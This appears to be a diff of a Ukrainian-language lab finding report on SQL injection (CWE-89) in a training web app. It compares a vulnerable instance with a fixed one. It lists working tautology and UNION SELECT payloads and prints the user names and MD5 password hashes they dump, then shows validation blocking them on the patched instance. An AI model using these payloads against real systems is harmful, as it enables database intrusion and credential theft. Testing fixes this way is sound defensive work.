@@ -1,8 +1,22 @@
-# F4_SQLI: SQL-ін'єкція у параметрі id
+# F4_SQLI: SQL-ін'єкція (UNION, витік хешів паролів) (CWE-89)
 
-Запит:
+== ВРАЗЛИВИЙ стенд 4280
 GET /vulnerabilities/sqli/?id=1' OR '1'='1&Submit=Submit
+  повернено записів: 5
+GET /vulnerabilities/sqli/?id=1' UNION SELECT user, password FROM users -- -&Submit=Submit
+  вилучено пар «користувач : MD5-хеш пароля»: 5
+    admin : 5f4dcc3b5aa765d61d8327deb882cf99
+    gordonb : e99a18c428cb38d5f260853678922e03
+    1337 : 8d3533d75ae2c3966d7e0d4fcc69216b
+    pablo : 0d107d09f5bbe40cade3de5c71e9e9b7
+    smithy : 5f4dcc3b5aa765d61d8327deb882cf99
 
-Кількість повернених записів (вхід '1' дав би 1): 5
-Умова '1'='1' істинна для всіх рядків, тому застосунок повертає всю таблицю users.
-Параметр підставляється в SQL-запит конкатенацією без параметризації.
+== ВИПРАВЛЕНИЙ стенд 4281
+GET /vulnerabilities/sqli/?id=1' OR '1'='1&Submit=Submit
+  повернено записів: 0
+GET /vulnerabilities/sqli/?id=1' UNION SELECT user, password FROM users -- -&Submit=Submit
+  вилучено пар «користувач : MD5-хеш пароля»: 0
+    <pre>User ID must be a positive integer.</pre>
+
+
+ВИСНОВОК: вразливість підтверджено на 4280: True; на 4281 експлойт заблоковано: True
